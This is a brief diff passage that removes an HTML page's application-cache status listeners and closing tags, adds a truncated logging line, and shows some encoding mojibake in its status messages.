-  appCache.addEventListener("obsolete", function () {
-    note("Manifest is obsolete; reload while online.");
-  }, false);
-  appCache.addEventListener("error", function () {
-    note("CACHE ERROR Ã¢â‚¬â€ check that cache.appcache is served as text/cache-manifest.");
-  }, false);
-  appCache.addEventListener("noupdate", function () {
-    note("UP TO DATE.");
-  }, false);
-  if (appCache.status === appCache.CACHED) note("READY Ã¢â‚¬â€ offline cache is available.");
-  else if (appCache.status === appCache.UNCACHED) note("Waiting for the first online cache download.");
-})();
-</script>
-
-</body>
-</html>
+                  plog("X1408
